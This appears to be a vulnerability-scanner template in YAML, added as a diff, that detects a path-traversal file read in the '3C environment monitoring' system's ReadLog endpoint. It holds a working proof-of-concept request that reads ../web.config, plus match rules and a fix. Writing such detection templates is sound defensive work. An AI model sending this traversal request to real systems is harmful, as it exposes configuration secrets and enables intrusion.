@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-3c-readlog-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ajax/sys/LogService.ashx?Method=ReadLog&FileName=../web.config'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: FileName 参数穿越读取应用 web.config 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '<configuration'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 3C环境自动监测
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 3C 环境自动监测监控系统 ReadLog 任意文件读取
+    Description: |
+      3C 环境自动监测监控系统 /ajax/sys/LogService.ashx 的 ReadLog 方法 FileName 参数
+      未做路径校验，可穿越读取任意文件。
+      判定依据（文件内容回显）：读取 web.config，只有响应包含 <configuration 节点特征才判定
+      漏洞，误报率较低。
+      已知边界：仅适用 .NET 部署；web.config 中不含 <configuration 的极端情况漏报。
+    Solution: |
+      对 FileName 做白名单校验；日志读取接口加鉴权。
+  en:
+    Name: 3C Environment Monitoring ReadLog Arbitrary File Read
+    Description: |
+      The FileName parameter of the ReadLog method in 3C environment monitoring
+      /ajax/sys/LogService.ashx lacks path validation, allowing traversal reads.
+      Detection (file content echo): reads web.config and requires the <configuration element in
+      the response.
+      Known limits: .NET deployments only.
+    Solution: |
+      Whitelist FileName; authenticate the log reading endpoint.
